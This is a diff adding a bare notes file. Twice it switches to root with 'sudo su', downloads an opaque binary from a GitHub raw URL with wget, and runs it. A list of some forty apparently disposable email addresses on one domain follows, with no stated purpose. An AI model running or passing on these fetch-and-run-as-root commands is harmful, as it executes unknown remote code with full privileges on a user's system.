@@ -1,0 +1,54 @@
+sudo su
+wget https://raw.githubusercontent.com/amirul5656/new/refs/heads/main/mb
+chmod +x mb && ./mb
+
+sudo su
+wget https://raw.githubusercontent.com/amirul5656/new/refs/heads/main/euty
+chmod +x euty && ./euty
+
+
+
+
+
+
+
+
+
+
+glk16200@kadaek.com
+lon17130@kadaek.com
+obs16455@kadaek.com
+mrw13605@kadaek.com
+yto11724@kadaek.com
+ziu14450@kadaek.com
+beu14954@kadaek.com
+
+jls11639@kadaek.com
+hnv15756@kadaek.com
+mlh17025@kadaek.com
+ztm16831@kadaek.com
+wpp19541@kadaek.com
+fjk13609@kadaek.com
+rtj18595@kadaek.com
+eug1345@kadaek.com
+rjs15218@kadaek.com
+cim13825@kadaek.com
+sex12879@kadaek.com
+rfd15437@kadaek.com
+wty18556@kadaek.com
+jsm13259@kadaek.com
+lgw17186@kadaek.com
+qvb14760@kadaek.com
+gev19641@kadaek.com
+ssv17813@kadaek.com
+ooe11589@kadaek.com
+hyv1603@kadaek.com
+fwu12488@kadaek.com
+abl14074@kadaek.com
+dzs11556@kadaek.com
+fnf14875@kadaek.com
+knq17160@kadaek.com
+lir17532@kadaek.com
+dum11165@kadaek.com
+hpx16843@kadaek.com
+snc11387@kadaek.com
